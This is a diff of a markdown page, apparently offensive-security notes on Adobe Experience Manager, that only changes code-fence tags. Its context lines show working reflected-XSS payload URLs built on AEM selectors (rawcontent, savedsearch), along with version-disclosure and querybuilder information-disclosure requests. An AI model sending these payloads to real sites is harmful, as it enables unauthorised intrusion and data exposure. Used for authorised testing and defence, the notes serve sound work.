@@ -21,7 +21,7 @@ attacker-controlled input that bypasses the normal rendering safeguards.
 
 ### Servlet
 
-```
+```text
 @Component(service = Servlet.class)
 @SlingServletResourceTypes(
     resourceTypes = "cq:Page",
@@ -49,7 +49,7 @@ requested with `.rawcontent.html`.
 The default AEM 404 reflects the requested path (sanitized). Adding `rawcontent`
 disables the sanitization → reflected XSS:
 
-```
+```text
 https://target/%3Cimg%20src=x%20onerror=alert(document.domain)%3E.rawcontent.html
 ```
 
@@ -63,7 +63,7 @@ When a custom 404 blocks version 1, chain a second selector. `savedsearch`
 outputs a custom **400** error page that also reflects the path. AEM allows
 multiple selectors, so combine them:
 
-```
+```text
 https://target/%3Cimg%20src=x%20onerror=alert(document.domain)%3E.savedsearch.rawcontent.html
 ```
 
@@ -93,7 +93,7 @@ separate HTML-injection bug.
 
 ### Servlet
 
-```
+```text
 @Component(service = Servlet.class)
 @SlingServletResourceTypes(
     resourceTypes = "cq:Page",
@@ -115,7 +115,7 @@ as a gadget catalogue, not two URLs.
 
 ### Version disclosure (fingerprint at scale)
 
-```
+```text
 https://target/content/<page>.listParagraphs.html?itemResourceType=/libs/granite/ui/components/shell/help/about/about.jsp&limit=1
 ```
 
@@ -124,7 +124,7 @@ nuclei fingerprint (see [fingerprinting-recon.md](fingerprinting-recon.md)).
 
 ### Information disclosure via querybuilder (SSRF to JCR search)
 
-```
+```text
 https://target/content/<page>.listParagraphs.html?itemResourceType=/bin/querybuilder.json&path=/content&limit=1
 ```
 
@@ -144,7 +144,7 @@ See [content-enumeration.md](content-enumeration.md).
 query parameter **without sanitization**. Reached via `listParagraphs`, query
 params pass through to the invoked resource:
 
-```
+```text
 https://target/content/<page>.listParagraphs.html?itemResourceType=/libs/cq/statistics/components/queries-by-result/html.jsp&path=%3Cimg%20src=x%20onerror=alert(document.domain)%3E&limit=1
 ```
 
